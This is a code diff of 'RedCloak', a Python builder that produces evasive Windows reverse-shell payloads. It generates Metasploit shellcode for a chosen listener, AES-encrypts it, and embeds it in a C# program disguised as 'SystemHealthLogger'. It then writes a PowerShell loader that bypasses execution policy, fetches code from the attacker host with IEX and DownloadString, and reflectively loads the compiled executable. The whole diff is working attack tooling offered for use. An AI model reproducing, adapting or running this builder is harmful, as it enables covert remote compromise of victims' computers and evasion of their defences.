@@ -5,24 +5,25 @@ import shutil
 import gzip
 import base64
 import time
+import hashlib
 from io import BytesIO
 import re
-import json
 import argparse
-from colorama import init, Fore
-from colorama import Fore, Style
+from colorama import init, Fore, Style
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import pad
 
 # =========================================================
-# RedClock Banner
+# RedCloak Banner
 # =========================================================
 
 def print_banner():
     banner = f"""{Fore.RED}
-  _____          _  _____ _             _    
- |  __ \\        | |/ ____| |           | |   
+  _____          _  _____ _             _
+ |  __ \\        | |/ ____| |           | |
  | |__) |___  __| | |    | | ___   __ _| | __
  |  _  // _ \\/ _` | |    | |/ _ \\ / _` | |/ /
- | | \\ \\  __/ (_| | |____| | (_) | (_| |   < 
+ | | \\ \\  __/ (_| | |____| | (_) | (_| |   <
  |_|  \\_\\___|\\__,_|\\_____|_|\\___/ \\__,_|_|\\_\\
 {Style.RESET_ALL}
 {Fore.CYAN}RedCloak | AES Shellcode Builder
@@ -34,7 +35,7 @@ Discord    : .alienone{Style.RESET_ALL}
     print(banner)
 
 # =========================================================
-# RedClock Progress Bar
+# RedCloak Progress Bar
 # =========================================================
 
 init(autoreset=True)
@@ -45,6 +46,33 @@ def redclock(steps, delay=0.2):
         print(Fore.RED + f"[{bar}] {step}")
         time.sleep(delay)
     print()
+
+# =========================================================
+# AES-256 ENCRYPTION (CryptoAPI-compatible)
+# =========================================================
+
+def aes_encrypt(shellcode_path, output_dir):
+    with open(shellcode_path, "rb") as f:
+        shellcode = f.read()
+
+    key_material = os.urandom(32)
+    derived_key = hashlib.sha256(key_material).digest()
+    iv = b'\x00' * 16
+
+    cipher = AES.new(derived_key, AES.MODE_CBC, iv)
+    ciphertext = cipher.encrypt(pad(shellcode, AES.block_size))
+
+    b64_key = base64.b64encode(key_material).decode()
+    b64_ct = base64.b64encode(ciphertext).decode()
+
+    payload_path = os.path.join(output_dir, "payload.txt")
+    with open(payload_path, "w") as f:
+        f.write("=== AES Key (Base64) ===\n")
+        f.write(b64_key + "\n\n")
+        f.write("=== Encrypted Shellcode (Base64) ===\n")
+        f.write(b64_ct + "\n")
+
+    return b64_key, b64_ct
 
 # =========================================================
 # ARGPARSE (CLI MODE)
@@ -80,230 +108,175 @@ def parse_args():
 
     return parser.parse_args()
 
-args = parse_args()
-
-payload = args.payload
-lhost = args.lhost
-lport = args.lport
-
-if __name__ == "__main__":
-    print_banner()
-
 # =========================================================
-# WSL CHECK
+# DEPENDENCY CHECK
 # =========================================================
 
-def check_wsl_installed():
-    if not shutil.which("wsl"):
-        print(Fore.RED + "[-] WSL not detected. RedClock cannot tick without Linux.")
-        print("    Install with: wsl --install")
-        sys.exit(1)
+def check_dependencies():
+    missing = []
+    if not shutil.which("msfvenom"):
+        missing.append("msfvenom (apt install metasploit-framework)")
+    if not shutil.which("mcs"):
+        missing.append("mcs (apt install mono-mcs)")
 
-    try:
-        result = subprocess.run(
-            ["wsl", "echo", "WSL_OK"],
-            capture_output=True,
-            text=True,
-            timeout=5
-        )
-        if result.returncode != 0 or "WSL_OK" not in result.stdout:
-            raise Exception
-    except Exception:
-        print(Fore.RED + "[-] WSL present but malfunctioning.")
-        print("    Try: wsl --status")
+    if missing:
+        print(Fore.RED + "[-] Missing dependencies:")
+        for m in missing:
+            print(Fore.RED + f"    - {m}")
         sys.exit(1)
 
     redclock([
-        "Initializing RedClock...",
-        "Locating WSL subsystem...",
-        "Linux bridge established",
-        "WSL operational"
+        "Initializing RedCloak...",
+        "msfvenom located",
+        "Mono compiler located",
+        "All dependencies ready"
     ])
 
-check_wsl_installed()
-
 # =========================================================
-# CONFIG LOAD & VALIDATION
+# MAIN
 # =========================================================
 
-print(Fore.CYAN + "[*] Loading operator configuration...")
+if __name__ == "__main__":
+    args = parse_args()
+    payload = args.payload
+    lhost = args.lhost
+    lport = args.lport
 
-try:
-    with open("config.json", "r") as f:
-        config = json.load(f)
-except FileNotFoundError:
-    print(Fore.RED + "[-] config.json missing. RedClock aborted.")
-    sys.exit(1)
+    print_banner()
+    check_dependencies()
 
-for key in ["MSBUILD_PATH", "WSL_BASE"]:
-    if key not in config:
-        print(Fore.RED + f"[-] Missing {key} in config.json")
-        sys.exit(1)
+    # =========================================================
+    # PATH SETUP
+    # =========================================================
 
-msbuild_path = config["MSBUILD_PATH"]
-wsl_base = config["WSL_BASE"]
+    BASE_DIR = os.path.abspath(os.path.dirname(__file__))
 
-if not os.path.exists(msbuild_path):
-    print(Fore.RED + "[-] MSBUILD_PATH invalid.")
-    sys.exit(1)
+    CS_DIR = os.path.join(BASE_DIR, "SystemHealthLogger", "SystemHealthLogger")
+    PROGRAM_CS = os.path.join(CS_DIR, "Program.cs")
+    ASSEMBLY_INFO = os.path.join(CS_DIR, "Properties", "AssemblyInfo.cs")
 
-if subprocess.run(["wsl", "test", "-d", wsl_base]).returncode != 0:
-    print(Fore.RED + "[-] WSL_BASE invalid.")
-    sys.exit(1)
+    # =========================================================
+    # OUTPUT DIRECTORY
+    # =========================================================
 
-redclock([
-    "Parsing config.json",
-    "MSBuild path verified",
-    "WSL base validated",
-    "Configuration locked"
-])
+    folder = f"{payload.replace('/', '_')}_{lhost.replace('.', '_')}_{lport}"
+    OUTDIR = os.path.join(BASE_DIR, "output", folder)
+    os.makedirs(OUTDIR, exist_ok=True)
 
-# =========================================================
-# PATH SETUP
-# =========================================================
+    redclock([
+        "Payload parameters locked",
+        "Creating output directory",
+        "Operation sandbox ready"
+    ])
 
-WIN_BASE = os.path.abspath(os.path.dirname(__file__))
+    # =========================================================
+    # MSFVENOM — generate raw shellcode
+    # =========================================================
 
-CS_PROJECT_DIR = os.path.join(WIN_BASE, "SystemHealthLogger", "SystemHealthLogger")
-CSPROJ = os.path.join(CS_PROJECT_DIR, "SystemHealthLogger.csproj")
-PROGRAM_CS = os.path.join(CS_PROJECT_DIR, "Program.cs")
-BUILT_EXE = os.path.join(CS_PROJECT_DIR, "bin", "x64", "Release", "SystemHealthLogger.exe")
+    shellcode_path = os.path.join(OUTDIR, "shellcode.bin")
 
-# =========================================================
-# OUTPUT DIRECTORY
-# =========================================================
+    subprocess.run(
+        [
+            "msfvenom",
+            "-p", payload,
+            f"LHOST={lhost}",
+            f"LPORT={lport}",
+            "-f", "raw",
+            "-a", "x64",
+            "--platform", "windows",
+            "-o", shellcode_path
+        ],
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+        check=True
+    )
 
-folder = f"{payload.replace('/', '_')}_{lhost.replace('.', '_')}_{lport}"
-OUTPUT_ROOT = os.path.join(WIN_BASE, "output")
-OUTDIR = os.path.join(OUTPUT_ROOT, folder)
+    redclock([
+        "Shellcode forged",
+        "Payload staged",
+        "Ready for encryption"
+    ])
 
-os.makedirs(OUTDIR, exist_ok=True)
-os.chdir(OUTDIR)
+    # =========================================================
+    # AES ENCRYPTION — Python (CryptoAPI-compatible)
+    # =========================================================
 
-redclock([
-    "Payload parameters locked",
-    "Creating output directory",
-    "Operation sandbox ready"
-])
+    aes_key, enc_sc = aes_encrypt(shellcode_path, OUTDIR)
 
-# =========================================================
-# MSFVENOM
-# =========================================================
+    redclock([
+        "AES key generated",
+        "Shellcode encrypted",
+        "Crypto artifacts ready"
+    ])
 
-shellcode_win = os.path.join(WIN_BASE, "shellcode.bin")
-shellcode_wsl = f"{wsl_base}/shellcode.bin"
+    # =========================================================
+    # PATCH Program.cs — inject key + ciphertext
+    # =========================================================
 
-subprocess.run(
-    [
-        "wsl", "msfvenom",
-        "-p", payload,
-        f"LHOST={lhost}",
-        f"LPORT={lport}",
-        "-f", "raw",
-        "-a", "x64",
-        "--platform", "windows",
-        "-o", shellcode_wsl
-    ],
-    stdout=subprocess.DEVNULL,
-    stderr=subprocess.DEVNULL,
-    check=True
-)
+    with open(PROGRAM_CS, "r") as f:
+        cs_original = f.read()
 
-redclock([
-    "Shellcode forged",
-    "Payload staged",
-    "Ready for encryption"
-])
+    cs_patched = re.sub(r'string\s+a\s*=\s*".*?";', f'string a = "{aes_key}";', cs_original)
+    cs_patched = re.sub(r'string\s+b\s*=\s*".*?";', f'string b = "{enc_sc}";', cs_patched)
 
-# =========================================================
-# AES ENCRYPTION
-# =========================================================
+    with open(PROGRAM_CS, "w") as f:
+        f.write(cs_patched)
 
-aes_dir = os.path.join(WIN_BASE, "AESShellcodeEncryptor", "AESShellcodeEncryptor")
-aes_csproj = os.path.join(aes_dir, "AESShellcodeEncryptor.csproj")
-aes_built = os.path.join(aes_dir, "bin", "x64", "Release", "AESShellcodeEncryptor.exe")
-aes_tmp = os.path.join(WIN_BASE, "AESShellcodeEncryptor.exe")
+    shutil.copy2(PROGRAM_CS, os.path.join(OUTDIR, "RedCloak.cs"))
 
-subprocess.run(
-    [msbuild_path, aes_csproj, "/t:Build", "/p:Configuration=Release", "/p:Platform=x64"],
-    stdout=subprocess.DEVNULL,
-    stderr=subprocess.DEVNULL,
-    check=True
-)
+    redclock([
+        "Program.cs loaded",
+        "AES key injected",
+        "RedCloak.cs archived"
+    ])
 
-shutil.copy2(aes_built, aes_tmp)
+    # =========================================================
+    # BUILD PAYLOAD — Mono mcs
+    # =========================================================
 
-subprocess.run(
-    f'"{aes_tmp}" shellcode.bin payload.txt',
-    shell=True,
-    cwd=WIN_BASE,
-    stdout=subprocess.DEVNULL,
-    stderr=subprocess.DEVNULL,
-    check=True
-)
+    exe_path = os.path.join(OUTDIR, "SystemHealthLogger.exe")
 
-os.remove(aes_tmp)
+    try:
+        subprocess.run(
+            [
+                "mcs",
+                "-platform:x64",
+                "-target:exe",
+                "-optimize+",
+                f"-out:{exe_path}",
+                "-r:System.dll",
+                "-r:System.Core.dll",
+                PROGRAM_CS,
+                ASSEMBLY_INFO
+            ],
+            capture_output=True,
+            text=True,
+            check=True
+        )
+    finally:
+        with open(PROGRAM_CS, "w") as f:
+            f.write(cs_original)
 
-redclock([
-    "AES engine compiled",
-    "Shellcode encrypted",
-    "Crypto artifacts ready"
-])
+    redclock([
+        "Mono compiler invoked",
+        "Payload compiled",
+        "EXE ready"
+    ])
 
-# =========================================================
-# PATCH Program.cs
-# =========================================================
+    # =========================================================
+    # PS1 LOADER — GZip + Base64 reflective loader
+    # =========================================================
 
-with open(os.path.join(WIN_BASE, "payload.txt"), "r") as f:
-    data = f.read()
+    with open(exe_path, "rb") as f:
+        exe_bytes = f.read()
 
-aes_key = re.search(r"AES Key.*?\n([A-Za-z0-9+/=]+)", data, re.S).group(1)
-enc_sc = re.search(r"Encrypted Shellcode.*?\n([A-Za-z0-9+/=]+)", data, re.S).group(1)
+    buf = BytesIO()
+    with gzip.GzipFile(fileobj=buf, mode="wb") as gz:
+        gz.write(exe_bytes)
 
-with open(PROGRAM_CS, "r") as f:
-    cs = f.read()
+    b64 = base64.b64encode(buf.getvalue()).decode()
 
-cs = re.sub(r'string\s+a\s*=\s*".*?";', f'string a = "{aes_key}";', cs)
-cs = re.sub(r'string\s+b\s*=\s*".*?";', f'string b = "{enc_sc}";', cs)
-
-with open(PROGRAM_CS, "w") as f:
-    f.write(cs)
-
-shutil.copy2(PROGRAM_CS, os.path.join(OUTDIR, "RedCloak.cs"))
-
-redclock([
-    "Program.cs loaded",
-    "AES key injected",
-    "RedCloak.cs archived"
-])
-
-# =========================================================
-# BUILD PAYLOAD
-# =========================================================
-
-subprocess.run(
-    [msbuild_path, CSPROJ, "/t:Build", "/p:Configuration=Release", "/p:Platform=x64"],
-    stdout=subprocess.DEVNULL,
-    stderr=subprocess.DEVNULL,
-    check=True
-)
-
-shutil.copy2(BUILT_EXE, os.path.join(OUTDIR, "SystemHealthLogger.exe"))
-
-# =========================================================
-# PS1 LOADER
-# =========================================================
-
-with open(os.path.join(OUTDIR, "SystemHealthLogger.exe"), "rb") as f:
-    exe_bytes = f.read()
-
-buf = BytesIO()
-with gzip.GzipFile(fileobj=buf, mode="wb") as gz:
-    gz.write(exe_bytes)
-
-b64 = base64.b64encode(buf.getvalue()).decode()
-
-ps1 = f"""if (-not [Environment]::Is64BitProcess -and [Environment]::Is64BitOperatingSystem) {{
+    ps1 = f"""if (-not [Environment]::Is64BitProcess -and [Environment]::Is64BitOperatingSystem) {{
     $ps64 = "$env:WINDIR\\Sysnative\\WindowsPowerShell\\v1.0\\powershell.exe"
     & $ps64 -NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('http://{lhost}/rev.ps1')"
     Start-Sleep -Seconds 45
@@ -318,20 +291,17 @@ $asm = [Reflection.Assembly]::Load($exeBytes)
 [SystemHealthLogger.MainController]::Main($null)
 """
 
-with open(os.path.join(OUTDIR, "rev.ps1"), "w", encoding="ascii") as f:
-    f.write(ps1)
+    with open(os.path.join(OUTDIR, "rev.ps1"), "w", encoding="ascii") as f:
+        f.write(ps1)
 
-# =========================================================
-# FINALIZE
-# =========================================================
+    # =========================================================
+    # FINALIZE
+    # =========================================================
 
-shutil.move(shellcode_win, os.path.join(OUTDIR, "shellcode.bin"))
-shutil.move(os.path.join(WIN_BASE, "payload.txt"), os.path.join(OUTDIR, "payload.txt"))
+    redclock([
+        "Artifacts generated",
+        "Workspace cleaned",
+        "RedCloak mission complete"
+    ])
 
-redclock([
-    "Artifacts moved",
-    "Workspace cleaned",
-    "RedClock mission complete"
-])
-
-print(Fore.GREEN + f"\n[+] Output ready at: {OUTDIR}")
+    print(Fore.GREEN + f"\n[+] Output ready at: {OUTDIR}")
